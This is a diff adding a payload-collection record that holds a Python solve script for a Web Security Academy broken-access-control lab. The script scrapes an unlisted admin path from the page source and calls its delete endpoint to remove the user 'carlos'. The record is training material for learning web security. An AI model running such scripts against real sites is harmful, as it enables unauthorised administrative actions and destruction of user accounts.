@@ -1,0 +1,19 @@
+id: wsa/broken-access-control/lab-02/access-control-lab-02.py
+title: access-control-lab-02.py
+category: Payloads
+tool: null
+vuln_class: Broken Access Control
+tags:
+- wsa
+- broken-access-control
+- python
+source_repo: Web-Security-Academy-Series
+source_path: broken-access-control/lab-02/access-control-lab-02.py
+source_url: https://gitlab.com/LinuxUser255/Web-Security-Academy-Series/-/blob/main/broken-access-control/lab-02/access-control-lab-02.py
+source_license: GPL-3.0-or-later
+upstream_hash: 3c2d0ff4b9873c7c43a88d80708c1e8f1108102e16ab61687caecd236a1de56f
+ingest_hash: 9fb07ccdd9636d1b8a9237883f6f9a19c2346e492a855302bcce7cdc4e6c63af
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# access-control-lab-02.py\n\n```python\n#!/usr/bin/env python3\n\nimport requests\nimport sys\nimport urllib3\nfrom bs4 import BeautifulSoup\nimport re\n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef delete_user(url):\n\n    r = requests.get(url, verify=False, proxies=proxies)\n\n    # Retrieve session cookie\n    session_cookie = r.cookies.get_dict().get('session')\n\n    # Retrieve the admin path\n    soup = BeautifulSoup(r.text, 'lxml')\n    admin_instances = soup.find(text=re.compile(\"/admin-\"))\n    admin_path = re.search(\"href', '(.*)'\", admin_instances).group(1)\n    \n    # Delete Carlos user\n    cookies = {'session': session_cookie}\n    delete_carlos_url = url + admin_path + '/delete?username=carlos'\n    r = requests.get(delete_carlos_url, cookies=cookies, verify=False, proxies=proxies)\n    if r.status_code == 200:\n        print('(+) Carlos user delete!')\n    else:\n        print('(-) Deletion failed.')\n        print('(-) Exiting script...')\n        sys.exit(-1)\n\ndef main():\n    if len(sys.argv) != 2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n\n    url = sys.argv[1]\n    print(\"(+) Deleting Carlos user...\")\n    delete_user(url)\n\nif __name__ == \"__main__\":\n    main()\n```"
